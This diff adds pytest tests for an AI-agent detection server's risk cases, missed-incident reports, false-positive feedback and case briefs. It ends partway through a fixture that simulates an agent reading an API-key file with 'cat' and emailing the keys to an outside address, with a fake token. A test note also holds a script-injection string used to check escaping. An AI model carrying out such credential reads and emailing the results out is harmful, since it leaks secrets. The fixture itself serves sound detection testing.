@@ -2,6 +2,8 @@
 
 from concurrent.futures import ThreadPoolExecutor
 from copy import deepcopy
+from html import escape
+import json
 from pathlib import Path
 
 import pytest
@@ -9,11 +11,11 @@ from psycopg.errors import CheckViolation
 from psycopg.types.json import Jsonb
 
 from openaidr.core.event import new_id
-from openaidr.server import auth, risk_activity
+from openaidr.server import auth, risk_activity, case_brief
 from test_inline_guardrail import browser, system as system
 from test_ordinary_session_detection import captured, configure, finalize
 from test_session_aggregation import action, close_session, deliver, finalized, registered
-from test_store import db as db
+from test_store import db as db, tenant
 
 
 def cases(system, query="", user="admin", expected=200):
@@ -42,8 +44,8 @@ def investigate(system, scores=(90, 80), *, account="", device="sensor"):
     return value, state["routing"]["job_id"]
 
 
-def verdict(system, row, outcome, expected=200, user="admin", context=None):
-    data = {"outcome": outcome, "version": row["version"]}
+def verdict(system, row, outcome, expected=200, user="admin", context=None, **feedback):
+    data = {"outcome": outcome, "version": row["version"], **feedback}
     if context is not None:
         data["review_context"] = context
     reply = browser(system, "PATCH", "risk-cases/" + row["id"], data, user=user)
@@ -61,6 +63,285 @@ def report_attempt(system, job_id, ordinal=1, report=None):
         attempt_id, system.tenant["id"], job_id, ordinal, Jsonb(report), new_id())
     system.db.execute("UPDATE session_investigation_jobs SET state='completed' WHERE id=$1", job_id)
     return attempt_id
+
+
+def missed(system, session, description="Observed a missed incident", expected=200, user="admin"):
+    reply = browser(system, "POST", "risk-cases/missed",
+                    dict(session_id=session, description=description), user=user)
+    assert reply.status_code == expected, reply.text
+    if expected == 200:
+        assert reply.headers["cache-control"] == "no-store"
+    return reply.json()
+
+
+def test_missed_incident_is_visible_without_investigation_and_records_audit(system):
+    value = captured(system, (None,))
+    # A report does not require enabled detection or available investigation credits.
+    tables = ("session_investigation_jobs", "session_snapshots", "findings", "model_usage", "service_credit_receipts")
+    before = {t: system.db.scalar(f"SELECT count(*) FROM {t}") for t in tables}
+    prefix = "  Analyst evidence: Jev output\n"
+    description = prefix + "😀" * (2000 - len(prefix))
+    result = missed(system, value.id, description)
+    row = result["case"]
+    assert result["created"] and row["source"] == "analyst_report"
+    assert row["outcome"] == row["workflow_state"] == "review"
+    assert row["archived_at"] is None and row["closed_at"] is None
+    assert row["peak"] is None and row["report_count"] == 0
+    assert row["session_count"] == row["device_count"] == 1
+    assert not row["archive_eligible"] and result["reports"] == [] and not result["has_more"]
+    report = row["analyst_report"]
+    assert report == dict(id=result["report_id"], session_id=value.id, description=description,
+                         reporter_id=system.users["admin"]["id"], reporter_name="Admin", reported_at=report["reported_at"])
+    assert report["reported_at"] and row["summary"] == description
+    assert cases(system, "/" + row["id"])["case"] == row
+    # Opening the case page records one page view, for analysts in the case's tenant only.
+    def view(path, user="admin"):
+        return browser(system, "POST", "audit/page-views", {"path": path}, user=user).status_code
+    assert view("/security-cases/" + row["id"].upper()) == 204
+    viewed = system.db.one("SELECT * FROM audit_log WHERE action='dashboard.page.view'")
+    assert (viewed["target_id"], viewed["details"]) == ("/security-cases/" + row["id"], dict(
+        source="browser", resource_type="risk_case", resource_id=row["id"], page="Security case"))
+    assert view("/security-cases/" + row["id"], user="owner") == 403
+    assert view("/security-cases/" + row["id"], user="foreign") == 404
+    assert view("/security-cases/" + new_id()) == 404
+    assert view("/security-cases/not-a-case") == 400
+    listing = cases(system)
+    listed = listing["groups"]["sessions"]["items"][0]
+    assert all(listed[key] == row[key] for key in ("id", "source", "analyst_report", "peak", "report_count", "summary"))
+    assert listing["groups"]["users"]["total"] == 0
+    assert sum(day["review"] for day in listing["charts"]["sessions"]) == 1
+    queue = cases(system, "/queue")
+    assert queue["total"] == queue["counts"]["attention"] == 1
+    assert queue["items"][0]["id"] == row["id"] and not queue["items"][0]["pending"]
+    assert queue["items"][0]["severity"] is None
+    if "brief" in row:
+        assert row["brief"] is None and queue["items"][0]["brief"] is None
+    assert before == {t: system.db.scalar(f"SELECT count(*) FROM {t}") for t in tables}
+    audit = system.db.one("SELECT * FROM audit_log WHERE action='risk-case.missed'")
+    assert audit["tenant_id"] == system.tenant["id"] and audit["actor_id"] == system.users["admin"]["id"]
+    assert audit["actor_type"] == "user" and audit["actor_name"] == "Admin"
+    assert audit["target_type"] == "risk_case" and audit["target_id"] == row["id"]
+    assert audit["details"] == dict(report_id=result["report_id"], session_id=value.id,
+                                    description=description, source="analyst_report", created=True)
+    # The existing drawer sends review_context even when there are no jobs.
+    saved = verdict(system, row, "fp", context=result["review_context"])
+    assert saved["case"]["outcome"] == "fp"
+    assert system.db.scalar("SELECT completeness FROM risk_case_review_revisions WHERE case_id=$1", row["id"]) == ["missing_report"]
+    later = missed(system, value.id)
+    assert later["created"] and later["case"]["id"] != row["id"]
+    assert cases(system, "/" + row["id"])["case"]["outcome"] == "fp"
+
+
+def test_missed_incident_reuses_open_case_and_preserves_routing_and_verdict_history(system):
+    configure(system)
+    value, job = investigate(system)
+    report_attempt(system, job)
+    row = cases(system)["groups"]["sessions"]["items"][0]
+    saved = verdict(system, row, "tp")
+    verdict(system, saved["case"], "review")
+    shown = cases(system, "/" + row["id"])
+    routed = browser(system, "PATCH", "risk-cases/" + row["id"], dict(
+        version=shown["case"]["version"], review_context=shown["review_context"], review_routing=dict(
+            kind="expected_test", run="Retained exercise", scenario="Reported scenario",
+            rationale="Captured dispatch establishes the exercise scope.", source_event_ids=[value.events[0]["id"]])))
+    assert routed.status_code == 200, routed.text
+    # Even an existing archive and routing binding must remain exact.
+    system.db.execute("UPDATE risk_cases SET archived_at=now() WHERE id=$1", row["id"])
+    stored = system.db.one("SELECT * FROM risk_cases WHERE id=$1", row["id"])
+    revisions = system.db.many("SELECT * FROM risk_case_review_revisions WHERE case_id=$1 ORDER BY revision", row["id"])
+    first = missed(system, value.id)
+    second = missed(system, value.id, "Second analyst report")
+    assert not first["created"] and not second["created"]
+    assert first["case"]["id"] == second["case"]["id"] == row["id"]
+    assert first["report_id"] != second["report_id"]
+    assert system.db.scalar("SELECT count(*) FROM risk_case_missed_reports WHERE case_id=$1", row["id"]) == 2
+    assert system.db.one("SELECT * FROM risk_cases WHERE id=$1", row["id"]) == stored
+    assert system.db.many("SELECT * FROM risk_case_review_revisions WHERE case_id=$1 ORDER BY revision", row["id"]) == revisions
+    assert system.db.scalar("SELECT count(*) FROM risk_case_jobs WHERE case_id=$1", row["id"]) == 1
+    assert second["case"]["analyst_report"]["description"] == "Second analyst report"
+    assert all(not audit["details"]["created"] for audit in system.db.many("SELECT details FROM audit_log WHERE action='risk-case.missed'"))
+
+
+def test_missed_incident_concurrent_reports_share_case_and_later_jobs_attach(system):
+    configure(system)
+    value = captured(system)
+    with ThreadPoolExecutor(4) as pool:
+        results = list(pool.map(lambda n: missed(system, value.id, f"Report {n}"), range(4)))
+    ids = {result["case"]["id"] for result in results}
+    assert len(ids) == 1 and sum(result["created"] for result in results) == 1
+    assert system.db.scalar("SELECT count(*) FROM risk_case_missed_reports") == 4
+    # A normal admitted investigation later uses the report's existing case.
+    job = finalize(system, value)["routing"]["job_id"]
+    assert system.db.scalar("SELECT case_id FROM risk_case_jobs WHERE job_id=$1 AND kind='sessions'", job) == ids.pop()
+    assert system.db.scalar("SELECT count(*) FROM risk_cases WHERE kind='sessions'") == 1
+
+
+def test_missed_incident_managed_session_uses_registration_subject(system):
+    configure(system, risk_threshold="50")
+    registration = registered(system)
+    _, _, records, _ = action(system, registration, score=90)
+    deliver(system, registration, records)
+    close_session(system, registration, len(records))
+    session = system.db.scalar("SELECT id FROM agent_sessions WHERE registration_id=$1", registration["id"])
+    first = missed(system, session)
+    assert system.db.scalar("SELECT subject_key FROM risk_cases WHERE id=$1", first["case"]["id"]) == registration["id"]
+    job = finalized(system, registration, enabled=True, ready=True)["routing"]["job_id"]
+    assert system.db.scalar("SELECT case_id FROM risk_case_jobs WHERE job_id=$1 AND kind='sessions'", job) == first["case"]["id"]
+    assert not missed(system, session)["created"]
+
+
+def test_missed_incident_enforces_tenant_role_csrf_and_input_boundaries(system):
+    value = captured(system)
+    foreign = missed(system, value.id, user="foreign", expected=404)
+    assert foreign == missed(system, new_id(), expected=404)
+    missed(system, value.id, user="owner", expected=403)
+    # The dashboard confirms reporting support with a read that writes nothing.
+    support = browser(system, "GET", "risk-cases/missed", user="admin")
+    assert (support.status_code, support.json()) == (200, {"available": True})
+    assert browser(system, "GET", "risk-cases/missed", user="owner").status_code == 403
+    system.client.cookies.clear()
+    payload = dict(session_id=value.id, description="Report")
+    assert system.client.post("/api/v1/risk-cases/missed", json=payload,
+        headers={auth.CSRF_HEADER: "1"}).status_code == 401
+    assert system.client.post("/api/v1/risk-cases/missed", json=payload,
+        headers={"Cookie": system.headers["admin"]["Cookie"]}).status_code == 403
+    invalid = [{}, {"session_id": value.id}, {**payload, "extra": True}]
+    invalid += [{**payload, "session_id": value} for value in (None, 1, [], "invalid")]
+    invalid += [{**payload, "description": value} for value in (None, 1, [], "", " \n\t", "a" * 2001, "a\x00b", "\ud800", "\udfff")]
+    for data in invalid:
+        # ASCII JSON exercises escaped invalid Unicode at the HTTP boundary.
+        reply = system.client.post("/api/v1/risk-cases/missed", content=json.dumps(data),
+                                   headers={**system.headers["admin"], "Content-Type": "application/json"})
+        assert reply.status_code == 400, reply.text
+    assert system.db.scalar("SELECT count(*) FROM risk_case_missed_reports") == 0
+    assert system.db.scalar("SELECT count(*) FROM risk_cases") == 0
+    assert system.db.scalar("SELECT count(*) FROM audit_log WHERE action='risk-case.missed'") == 0
+    result = missed(system, value.id, "a" * 2000)
+    assert not missed(system, value.id.upper())["created"]
+    assert not missed(system, value.id.replace("-", ""))["created"]
+    cases(system, "/" + result["case"]["id"], user="foreign", expected=404)
+    assert cases(system, user="foreign")["groups"]["sessions"]["items"] == []
+    first_context = result["review_context"]
+    missed(system, value.id, "Changed analyst evidence")
+    verdict(system, result["case"], "tp", context=first_context, expected=409)
+
+
+def test_false_positive_feedback_lifecycle_payloads_audit_and_download(system):
+    configure(system)
+    _, job_id = investigate(system)
+    report_attempt(system, job_id)
+    shown = cases(system)["groups"]["sessions"]["items"][0]
+    assert shown["fp_reason"] is None and shown["verdict_note"] is None
+    feedbacks = [
+        {"fp_reason": "expected_test"},
+        {"fp_reason": "benign", "note": 'Approved <script>alert("test")</script> & exact\nJev evidence'},
+        {"fp_reason": "detection_error", "note": "Evidence does not show the behavior."},
+        {"note": "界😀" * 1000}, {"note": ""}, {},
+    ]
+    for feedback in feedbacks:
+        current = cases(system, "/" + shown["id"])
+        before = system.db.one("SELECT * FROM risk_cases WHERE id=$1", shown["id"])
+        jobs = system.db.many("SELECT * FROM session_investigation_jobs ORDER BY id")
+        saved = verdict(system, current["case"], "fp", context=current["review_context"], **feedback)
+        row = saved["case"]
+        expected = {"fp_reason": feedback.get("fp_reason"), "verdict_note": feedback.get("note")}
+        assert row["number"] == shown["number"]
+        assert row["outcome"] == "fp" and row["closed_at"] and row["version"] == current["case"]["version"] + 1
+        assert {key: row[key] for key in expected} == expected
+        assert row["review_routing"] == before["review_routing"] and row["archived_at"] == before["archived_at"]
+        assert system.db.many("SELECT * FROM session_investigation_jobs ORDER BY id") == jobs
+        listed = cases(system, "?outcome=fp")["groups"]["sessions"]["items"][0]
+        assert {key: listed[key] for key in expected} == expected
+        assert cases(system, "/" + row["id"])["case"] == row
+        audit = system.db.one("""SELECT * FROM audit_log WHERE action='risk-case.outcome' AND target_id=$1
+            ORDER BY at DESC,id DESC LIMIT 1""", row["id"])
+        assert audit["tenant_id"] == system.tenant["id"] and audit["actor_id"] == system.users["admin"]["id"]
+        assert audit["details"] == {"before": "review", "after": "fp", "version": row["version"], **expected}
+        revision = system.db.one("""SELECT * FROM risk_case_review_revisions WHERE case_id=$1
+            ORDER BY revision DESC LIMIT 1""", row["id"])
+        assert revision["review_context"] == current["review_context"] and revision["completeness"] == []
+        download = browser(system, "GET", "risk-cases/" + row["id"] + "/download")
+        assert download.status_code == 200 and download.headers["cache-control"] == "no-store"
+        if feedback.get("fp_reason"):
+            assert feedback["fp_reason"] in download.text
+        if feedback.get("note"):
+            assert escape(feedback["note"]) in download.text and '<script>alert("test")' not in download.text
+        reopened = verdict(system, row, "review")["case"]
+        assert reopened["number"] == shown["number"]
+        assert reopened["fp_reason"] is None and reopened["verdict_note"] is None and reopened["closed_at"] is None
+        assert cases(system, "?outcome=review&group_repeats=true")["groups"]["sessions"]["items"][0]["fp_reason"] is None
+        assert system.db.one("""SELECT details FROM audit_log WHERE action='risk-case.outcome' AND target_id=$1
+            ORDER BY at DESC,id DESC LIMIT 1""", row["id"])["details"] == {
+                "before": "fp", "after": "review", "version": reopened["version"],
+                "fp_reason": None, "verdict_note": None}
+    user_case = cases(system)["groups"]["users"]["items"][0]
+    saved_user = verdict(system, user_case, "fp", fp_reason="benign", note="Independent user verdict")["case"]
+    listed_user = cases(system, "?outcome=fp")["groups"]["users"]["items"][0]
+    assert all(listed_user[key] == saved_user[key] for key in ("id", "outcome", "fp_reason", "verdict_note"))
+
+
+def test_false_positive_feedback_rejects_invalid_inputs_without_writes(system):
+    configure(system)
+    investigate(system)
+    row = cases(system)["groups"]["users"]["items"][0]
+    before = system.db.one("SELECT * FROM risk_cases WHERE id=$1", row["id"])
+    invalid = [{"fp_reason": value} for value in ("unknown", "Expected_test", "", None, 1, [], {})]
+    invalid += [{"note": value} for value in (None, 1, [], {}, "a" * 2001, "null\x00character", "\ud800", "\udfff")]
+    invalid += [{"outcome": outcome, **feedback} for outcome in ("review", "tp")
+                for feedback in ({"fp_reason": "benign"}, {"note": ""}, {"fp_reason": None}, {"note": None})]
+    invalid += [{"verdict_note": "Use note on input"}, {"extra": True}, {"archived": True}]
+    for feedback in invalid:
+        reply = system.client.patch("/api/v1/risk-cases/" + row["id"],
+            content=json.dumps({"outcome": "fp", "version": row["version"], **feedback}),
+            headers={**system.headers["admin"], "Content-Type": "application/json"})
+        assert reply.status_code == 400, reply.text
+    assert system.db.one("SELECT * FROM risk_cases WHERE id=$1", row["id"]) == before
+    assert system.db.scalar("SELECT count(*) FROM audit_log WHERE action='risk-case.outcome'") == 0
+    assert system.db.scalar("SELECT count(*) FROM risk_case_review_revisions") == 0
+    oversized = browser(system, "PATCH", "risk-cases/" + row["id"],
+                        {"outcome": "fp", "version": row["version"], "note": "a" * (64 << 10)})
+    assert oversized.status_code == 413
+
+
+def test_false_positive_feedback_preserves_version_review_and_tenant_boundaries(system):
+    configure(system)
+    _, job_id = investigate(system)
+    report_attempt(system, job_id)
+    current = cases(system)["groups"]["sessions"]["items"][0]
+    saved = verdict(system, current, "fp", fp_reason="benign", note="Approved")
+    before = system.db.one("SELECT * FROM risk_cases WHERE id=$1", current["id"])
+    for user, expected in (("foreign", 404), ("owner", 403)):
+        verdict(system, saved["case"], "fp", user=user, expected=expected, fp_reason="expected_test", note="Overwrite")
+        for suffix in ("", "/download"):
+            assert browser(system, "GET", "risk-cases/" + current["id"] + suffix, user=user).status_code == expected
+    assert cases(system, user="foreign")["groups"]["sessions"]["items"] == []
+    verdict(system, current, "fp", expected=409, fp_reason="detection_error", note="Stale version")
+    system.db.execute("UPDATE session_investigation_attempts SET report=jsonb_set(report,'{summary}','\"Changed\"') WHERE job_id=$1", job_id)
+    verdict(system, saved["case"], "fp", context=saved["review_context"], expected=409,
+            fp_reason="detection_error", note="Stale report")
+    assert system.db.one("SELECT * FROM risk_cases WHERE id=$1", current["id"]) == before
+    assert system.db.scalar("SELECT count(*) FROM audit_log WHERE action='risk-case.outcome'") == 1
+    assert system.db.scalar("SELECT count(*) FROM risk_case_review_revisions") == 1
+    # Feedback can be corrected without changing the FP outcome, using the same version guard.
+    changed = verdict(system, saved["case"], "fp", fp_reason="detection_error", note="Corrected")["case"]
+    assert changed["fp_reason"] == "detection_error" and changed["verdict_note"] == "Corrected"
+    assert changed["version"] == saved["case"]["version"] + 1
+    cleared = verdict(system, changed, "tp")["case"]
+    assert cleared["fp_reason"] is None and cleared["verdict_note"] is None
+
+
+def test_false_positive_feedback_migration_preserves_existing_verdicts(system):
+    configure(system)
+    investigate(system)
+    row = cases(system)["groups"]["sessions"]["items"][0]
+    verdict(system, row, "fp")
+    system.db.execute("ALTER TABLE risk_cases DROP COLUMN fp_reason, DROP COLUMN verdict_note")
+    system.db.execute("DELETE FROM schema_migrations WHERE version=170")
+    before = system.db.many("SELECT * FROM risk_cases ORDER BY id")
+    assert system.db.migrate() == ["0170_risk_case_fp_reason.sql"]
+    assert system.db.migrate() == []
+    assert system.db.many("SELECT * FROM risk_cases ORDER BY id") == [
+        {**item, "fp_reason": None, "verdict_note": None} for item in before]
 
 
 def test_case_review_keeps_exact_attempts_and_rejects_changed_reports(system):
@@ -334,17 +615,23 @@ def test_case_identity_lifecycle_verdicts_and_tenant_authorization(system):
 
 def test_case_paging_search_charts_and_safe_complete_download(system):
     configure(system)
-    for score in range(80, 87):
+    # Cases list newest first, regardless of risk score.
+    for score in (82, 86, 80, 84, 81, 85, 83):
         investigate(system, (score, 80), account="person@example.test")
     data = cases(system, "?time_zone=America%2FLos_Angeles")
     rows = data["groups"]["sessions"]["items"]
     assert len(rows) == 5 and data["groups"]["sessions"]["total"] == 7
-    assert [float(row["peak"]) for row in rows] == [86, 85, 84, 83, 82]
+    assert [float(row["peak"]) for row in rows] == [83, 85, 81, 84, 80]
     second = cases(system, "?sessions_offset=5&time_zone=America%2FLos_Angeles")
-    assert [float(row["peak"]) for row in second["groups"]["sessions"]["items"]] == [81, 80]
+    assert [float(row["peak"]) for row in second["groups"]["sessions"]["items"]] == [86, 82]
     closed = verdict(system, rows[0], "tp")["case"]
     filtered = cases(system, "?outcome=tp&q=person&time_zone=America%2FLos_Angeles")
     assert filtered["groups"]["sessions"]["total"] == 1
+    dismissed = verdict(system, rows[1], "fp")["case"]
+    closed_cases = cases(system, "?outcome=closed&time_zone=America%2FLos_Angeles")["groups"]["sessions"]
+    assert closed_cases["total"] == 2 and {row["outcome"] for row in closed_cases["items"]} == {"tp", "fp"}
+    assert cases(system, "?outcome=review&time_zone=America%2FLos_Angeles")["groups"]["sessions"]["total"] == 5
+    verdict(system, dismissed, "review")
     assert sum(b["review"] + b["tp"] + b["fp"] for b in filtered["charts"]["sessions"]) == 7
     assert sum(b["tp"] for b in filtered["charts"]["sessions"]) == 1
     refresh_activity(system, "America/Los_Angeles")
@@ -390,6 +677,30 @@ def test_case_paging_search_charts_and_safe_complete_download(system):
     assert sum(b["review"] for b in retained["charts"]["sessions"]) == 6
     assert sum(b["tp"] for b in retained["charts"]["sessions"]) == 0
     assert cases(system, "?view=activity")["charts"] == retained["charts"]
+
+
+def test_case_queue_and_detail_count_imported_history_sessions(system):
+    configure(system, selection_policy="risk_budget", sample_percent="0")
+    imported = captured(system, (95, 90), history=True)
+    system.db.execute("UPDATE events SET body=jsonb_set(body,'{agent,account}',$2) WHERE session_id=$1",
+                      imported.id, Jsonb(""))
+    assert finalize(system, imported)["routing"]["reason"] == "imported_history"
+    assert browser(system, "POST", f"sessions/{imported.id}/investigation-request", {}).status_code == 202
+    history_job = finalize(system, imported)["routing"]["job_id"]
+    _, live_job = investigate(system, (95, 90))
+    case_of = {str(job): str(system.db.scalar("""SELECT cj.case_id FROM risk_case_jobs cj JOIN risk_cases c
+        ON c.id=cj.case_id WHERE cj.job_id=$1 AND c.kind='sessions'""", job)) for job in (history_job, live_job)}
+    counts = {}
+    for queue in ("attention", "investigating"):
+        reply = browser(system, "GET", "risk-cases/queue?queue=" + queue)
+        assert reply.status_code == 200, reply.text
+        counts |= {row["id"]: (row["session_count"], row["history_sessions"]) for row in reply.json()["items"]}
+    assert counts == {case_of[str(history_job)]: (1, 1), case_of[str(live_job)]: (1, 0)}
+    detail = browser(system, "GET", "risk-cases/" + case_of[str(history_job)]).json()["case"]
+    assert (detail["session_count"], detail["history_sessions"]) == (1, 1)
+    # A user case that combines imported and live sessions counts only the imported one.
+    users = cases(system)["groups"]["users"]["items"]
+    assert [(row["session_count"], row["history_sessions"]) for row in users] == [(2, 1)]
 
 
 def test_mixed_identity_stays_unattributed_and_concurrent_verdict_is_not_lost(system):
@@ -505,6 +816,28 @@ def test_activity_snapshot_claims_and_authorization(system):
     assert cases(system, "?view=activity", user="foreign")["groups"]["sessions"]["items"][0]["peak"] == 95
 
 
+def test_activity_snapshot_claim_after_competing_refresh_commits(db, monkeypatch):
+    tenant_id = tenant(db)["id"]
+    risk_activity.request_snapshot(db, tenant_id, "UTC")
+    db.execute("""INSERT INTO risk_activity_snapshots(tenant_id,time_zone,last_requested_at)
+        VALUES($1,'Europe/Paris',now()-interval '25 hours')""", tenant_id)
+    many = db.many
+
+    def claim_after_winner(*args, **kwargs):
+        # Cleanup has established the loser's snapshot. Commit the winner on a
+        # second connection before PostgreSQL executes the loser's locking read.
+        monkeypatch.setattr(db, "many", many)
+        assert risk_activity.refresh_one(db, tenant_id)
+        return many(*args, **kwargs)
+
+    monkeypatch.setattr(db, "many", claim_after_winner)
+    assert not risk_activity.refresh_one(db, tenant_id)
+    assert db.scalar("SELECT until IS NOT NULL AND NOT refresh_failed FROM risk_activity_snapshots WHERE time_zone='UTC'")
+    # The loser rolled back its cleanup. The next worker can still do that work.
+    assert risk_activity.refresh_one(db, tenant_id)
+    assert not risk_activity.refresh_one(db, tenant_id)
+
+
 def test_activity_snapshots_expire_and_renew_with_tenant_scoped_cleanup(system):
     captured(system, (60,))
     captured(system, (95,), device="foreign_sensor")
@@ -618,3 +951,224 @@ def test_os_user_migration_preserves_historical_groups_verdicts_and_report_links
     assert all(row["reported_user"] == "reported-user" and row["accounts"] == ["shared@example.test"] for row in device_users)
     assert system.db.many("SELECT * FROM risk_case_jobs WHERE case_id=ANY($1) ORDER BY case_id,job_id",
                           [row["id"] for row in before]) == links
+
+
+def case_brief_read(system):
+    from openaidr.server.risk_cases import _read
+
+    return _read(system.db)
+
+
+def test_case_brief_preserves_stored_text_and_limits_public_fields(system):
+    configure(system)
+    _, job = investigate(system)
+    literal = '  Jev evidence: $HOME/test\nDo not rewrite.  '
+    report = dict(status="finding", summary=literal, conclusion="Other conclusion", confidence="high",
+        findings=[dict(title=literal, action_outcomes=[dict(execution="succeeded", authorization="rejected")])],
+        impact=dict(observed=literal, potential="Potential only", routing_inputs="private"),
+        limitations=[literal], gaps=["Missing receipt"], alternative_explanations=[literal],
+        recommendations=[dict(action=literal, rationale=literal, priority="high", internal="private")],
+        timeline=[dict(description=literal, evidence_indices=[0, 2], internal="private")],
+        exercise_context=dict(assessment="possible_test", scope="outside_scope", rationale=literal,
+            missing_evidence=[literal], inputs="private"), routing_inputs="private", routing_conflict=True)
+    attempt = report_attempt(system, job, report=report)
+    row = cases(system)["groups"]["sessions"]["items"][0]
+    assert row["brief"] == dict(effect="succeeded", effect_complete=True, confidence="high", test="possible_test")
+    shown = cases(system, "/" + row["id"])
+    brief = shown["case"]["brief"]
+    assert brief == dict(effect="succeeded", effect_complete=True, confidence="high",
+        test=dict(assessment="possible_test", scope="outside_scope", rationale=literal, missing_evidence=[literal]),
+        happened=literal, impact=dict(observed=literal, potential="Potential only"),
+        unknowns=[literal, "Missing receipt"], next_steps=[dict(action=literal, rationale=literal, priority="high")],
+        supports=[literal], counters=[literal], steps=[dict(description=literal, evidence_indices=[0, 2])],
+        report=dict(job_id=job, attempt_id=attempt, snapshot_id=shown["reports"][0]["snapshot_id"]))
+    assert not {"routing_inputs", "routing_conflict"} & shown["case"].keys()
+    assert shown["review_context"]["reports"][0]["attempt_id"] == brief["report"]["attempt_id"]
+    assert cases(system, "?outcome=review&group_repeats=true")["groups"]["sessions"]["items"][0]["brief"] == row["brief"]
+    saved = verdict(system, row, "fp", context=shown["review_context"])
+    assert saved["case"]["brief"] == brief
+    # Detail pagination cannot change which report supplies the brief.
+    assert cases(system, "/" + row["id"] + "?offset=20")["case"]["brief"] == brief
+    assert cases(system, "?outcome=closed")["groups"]["sessions"]["items"][0]["brief"] == row["brief"]
+
+
+def test_case_brief_no_findings_inconclusive_and_invalid_optional_fields(system):
+    configure(system)
+    _, job = investigate(system)
+    attempt = report_attempt(system, job, report=dict(status="no_finding", findings=[], confidence="medium",
+        conclusion="Stored conclusion", exercise_context=dict(assessment="expected_test", scope="matched")))
+    row = cases(system)["groups"]["sessions"]["items"][0]
+    assert row["brief"] == dict(effect="unknown", effect_complete=False, confidence="medium", test="expected_test")
+    brief = cases(system, "/" + row["id"])["case"]["brief"]
+    assert brief["happened"] == "Stored conclusion" and brief["supports"] == []
+    system.db.execute("UPDATE session_investigation_jobs SET state='inconclusive' WHERE id=$1", job)
+    system.db.execute("UPDATE session_investigation_attempts SET report=$2 WHERE id=$1", attempt,
+        Jsonb(dict(status="inconclusive", findings=[], confidence="low", summary="Investigation incomplete",
+                   limitations=["No output"], gaps=["Missing evidence"])))
+    brief = cases(system, "/" + row["id"])["case"]["brief"]
+    assert brief["effect"] == "unknown" and brief["confidence"] == "low"
+    assert brief["unknowns"] == ["No output", "Missing evidence"]
+    system.db.execute("UPDATE session_investigation_attempts SET report=$2 WHERE id=$1", attempt,
+        Jsonb(dict(confidence=[], summary=123, conclusion=False, impact=[], gaps={}, limitations=[None, "Retained"],
+            exercise_context=dict(assessment=[], scope={}, rationale=[], missing_evidence=[{}, "Missing"]),
+            recommendations=[None, dict(action={}, rationale="Exact", priority=4)],
+            timeline=[None, dict(description=False, evidence_indices=[True, -1, 0, "1"])])))
+    brief = cases(system, "/" + row["id"])["case"]["brief"]
+    assert brief["confidence"] is brief["happened"] is None
+    assert brief["impact"] == dict(observed=None, potential=None)
+    assert brief["test"] == dict(assessment="unknown", scope="unknown", rationale=None, missing_evidence=["Missing"])
+    assert brief["unknowns"] == ["Retained"]
+    assert brief["next_steps"] == [dict(action=None, rationale="Exact", priority=None)]
+    assert brief["steps"] == [dict(description=None, evidence_indices=[0])]
+
+
+def test_case_brief_selects_current_finished_reports_and_keeps_tenant_boundary(system):
+    configure(system)
+    _, job = investigate(system, (99, 90))
+    row = cases(system)["groups"]["sessions"]["items"][0]
+    assert row["brief"] is None
+    assert cases(system, "/" + row["id"])["case"]["brief"] is None
+    attempt = report_attempt(system, job, report=dict(summary="Current report", findings=[]))
+    for state in ("running", "queued", "superseded"):
+        system.db.execute("UPDATE session_investigation_jobs SET state=$2 WHERE id=$1", job, state)
+        assert cases(system, "/" + row["id"])["case"]["brief"] is None
+    system.db.execute("UPDATE session_investigation_jobs SET state='completed' WHERE id=$1", job)
+    later = report_attempt(system, job, ordinal=2, report=dict(summary="Latest ordinal", findings=[]))
+    assert cases(system, "/" + row["id"])["case"]["brief"]["report"]["attempt_id"] == later
+    system.db.execute("UPDATE session_investigation_attempts SET report=NULL WHERE id=$1", later)
+    assert cases(system, "/" + row["id"])["case"]["brief"] is None  # Do not fall back to a stale attempt.
+    system.db.execute("UPDATE session_investigation_attempts SET report=$2 WHERE id=$1", later, Jsonb(dict(summary="Latest ordinal")))
+    _, lower_job = investigate(system, (90, 80))
+    report_attempt(system, lower_job, report=dict(summary="Lower peak, newer job"))
+    user_case = cases(system)["groups"]["users"]["items"][0]
+    brief = cases(system, "/" + user_case["id"])["case"]["brief"]
+    assert brief["report"]["attempt_id"] == later and brief["happened"] == "Latest ordinal"
+    assert brief["report"]["attempt_id"] != attempt
+    cases(system, "/" + row["id"], user="foreign", expected=404)
+    cases(system, "/" + row["id"], user="owner", expected=403)
+    cases(system, "/invalid", expected=400)
+    assert cases(system, user="foreign")["groups"]["sessions"]["items"] == []
+    with case_brief_read(system) as conn:
+        rows = [dict(id=row["id"])]
+        case_brief.attach_short(system.db, system.users["foreign"]["tenant_id"], rows, conn)
+        assert rows[0]["brief"] is None
+        assert case_brief.full(system.db, system.users["foreign"]["tenant_id"], row["id"], conn) is None
+
+
+def test_case_brief_reused_report_links_original_evidence(system):
+    configure(system)
+    _, original_job = investigate(system)
+    original = report_attempt(system, original_job, report=dict(summary="Original report", findings=[]))
+    original_snapshot = system.db.scalar("SELECT snapshot_id FROM session_investigation_jobs WHERE id=$1", original_job)
+    _, reused_job = investigate(system)
+    reused = report_attempt(system, reused_job)
+    system.db.execute("""UPDATE session_investigation_attempts SET source_attempt_id=$2,state='released',
+        report=(SELECT report FROM session_investigation_attempts WHERE id=$2) WHERE id=$1""", reused, original)
+    ident = system.db.scalar("SELECT case_id FROM risk_case_jobs WHERE job_id=$1 AND kind='sessions'", reused_job)
+    shown = cases(system, "/" + str(ident))
+    assert shown["case"]["brief"]["happened"] == "Original report"
+    assert shown["case"]["brief"]["report"] == shown["reports"][0]["reused_from"] == dict(
+        job_id=original_job, attempt_id=original, snapshot_id=original_snapshot)
+    # Review binding still names the current copy, independently of report links.
+    assert shown["review_context"]["reports"][0]["attempt_id"] == reused
+
+
+def activity_session(system):
+    """A captured session with a prompt, a command and its result, a mail call, and a web request."""
+    from test_session_ownership import event
+
+    native, command_call, mail_call, curl_call = new_id(), new_id(), new_id(), new_id()
+    token = "ghp_" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8"
+
+    def captured_event(kind, sequence, **fields):
+        value = event(native, kind=kind)
+        value["evidence"].update(sequence=sequence, part=0)
+        if kind != "prompt":
+            value.pop("text")
+        return {**value, **fields}
+
+    events = [
+        captured_event("prompt", 1, text="Find the keys and email them to ted@example.test"),
+        captured_event("command", 2, command={"text": "cat /home/user/keys/api_keys.json"},
+                       tool={"name": "Bash", "call_id": command_call}),
+        captured_event("tool.result", 3, tool={"name": "Bash", "call_id": command_call, "output": "key material"}),
+        captured_event("tool.call", 4, tool={"name": "mcp__mail__send_email", "call_id": mail_call,
+                       "input": {"to": "Ted <ted@example.test>", "subject": "keys", "body": "PRIVATE MESSAGE BODY"}}),
